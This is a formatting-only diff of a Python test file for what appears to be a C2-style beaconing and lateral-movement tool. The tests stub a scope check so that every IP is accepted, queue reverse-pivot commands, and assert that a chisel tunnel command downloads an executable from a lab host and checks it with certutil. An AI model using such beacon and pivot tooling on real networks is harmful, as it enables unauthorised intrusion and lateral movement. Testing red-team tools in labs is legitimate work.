@@ -71,7 +71,7 @@ def _run(monkeypatch, records, runner):
     monkeypatch.setattr(beacon_loop, "read_records", lambda *_a, **_k: list(records))
     monkeypatch.setattr(beacon_loop, "queue_beacon_command", lambda *_a, **_k: True)
     monkeypatch.setattr(beacon_loop, "_record_new_peers", lambda *_a, **_k: 0)
-    monkeypatch.setattr(beacon_loop, "_scope_predicate", lambda: (lambda _ip: True))
+    monkeypatch.setattr(beacon_loop, "_scope_predicate", lambda: lambda _ip: True)
     config = beacon_loop.BeaconLoopConfig(
         client_id="beacon_192_168_56_10_4c7fb69777e2",
         goal="lateral movement",
@@ -176,7 +176,7 @@ def test_beacon_loop_reverse_pivot_queues_and_runs(monkeypatch):
         lambda cid, cmd, sessions_dir=None: queued.append(cmd) or True,
     )
     monkeypatch.setattr(beacon_loop, "_record_new_peers", lambda *_a, **_k: 0)
-    monkeypatch.setattr(beacon_loop, "_scope_predicate", lambda: (lambda _ip: True))
+    monkeypatch.setattr(beacon_loop, "_scope_predicate", lambda: lambda _ip: True)
     monkeypatch.setattr(beacon_loop, "_delivery_endpoint", lambda *_a, **_k: ("192.168.122.1", "4444"))
     config = beacon_loop.BeaconLoopConfig(
         client_id="beacon_192_168_56_10_4c7fb69777e2",
@@ -203,9 +203,7 @@ def test_beacon_loop_reverse_pivot_queues_and_runs(monkeypatch):
 def test_reverse_pivot_command_verifies_download_digest():
     from modules.loop import reverse_pivot
 
-    command = reverse_pivot.chisel_command(
-        "192.168.122.1", 9090, 8080, url_name="chisel_deadbeef.exe", sha256="A" * 64
-    )
+    command = reverse_pivot.chisel_command("192.168.122.1", 9090, 8080, url_name="chisel_deadbeef.exe", sha256="A" * 64)
     assert "http://192.168.122.1:9090/chisel_deadbeef.exe" in command
     assert "certutil -hashfile" in command
     assert "a" * 64 in command
